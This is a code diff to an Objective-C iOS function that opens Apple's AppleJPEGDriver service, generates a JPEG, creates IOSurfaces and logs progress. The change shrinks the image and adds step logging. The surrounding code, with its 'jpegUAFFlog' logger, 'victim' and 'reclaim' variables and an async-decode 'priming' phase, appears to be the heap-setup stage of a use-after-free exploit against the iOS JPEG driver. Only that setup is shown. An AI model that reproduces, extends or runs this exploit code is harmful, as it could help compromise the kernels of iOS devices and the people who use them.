@@ -3087,14 +3087,22 @@ NSString *ModJPEGCameraPrime(void) {
                         IOServiceMatching("AppleJPEGDriver"));
     if (!svc) { [out appendString:@"AppleJPEGDriver: service not found\n"]; return out; }
 
-    const uint32_t W = 2048, H = 2048;
+    const uint32_t W = 1024, H = 1024;
+    jpegUAFFlog(@"step: generating JPEG");
+    AveLog(@"    step: generating JPEG");
     UIGraphicsBeginImageContext(CGSizeMake(W, H));
     [[UIColor redColor] setFill];
     UIRectFill(CGRectMake(0, 0, W, H));
     UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
     UIGraphicsEndImageContext();
     NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    jpegUAFFlog([NSString stringWithFormat:@"step: JPEG %lu B",
+                 (unsigned long)jpeg.length]);
+    AveLog([NSString stringWithFormat:@"    step: JPEG %lu B",
+            (unsigned long)jpeg.length]);
     if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOObjectRelease(svc); return out; }
+    jpegUAFFlog(@"step: creating surfaces");
+    AveLog(@"    step: creating surfaces");
     IOSurfaceRef src = jpegMakeSrc(jpeg), dst = jpegMakeDst(W, H);
     if (!src || !dst) {
         [out appendString:@"surface creation failed\n"];
@@ -3107,6 +3115,8 @@ NSString *ModJPEGCameraPrime(void) {
     NSString *hdr = [NSString stringWithFormat:@"src=%u dst=%u jpeg=%lu B",
                      sID, dID, (unsigned long)jpeg.length];
     jpegUAFFlog(hdr); [out appendFormat:@"%@\n", hdr];
+    jpegUAFFlog(@"step: priming");
+    AveLog(@"    step: priming");
 
     // ---- phase 1: prime with async decodes, then close -------------------
     int victim = 0, reclaim = 0;
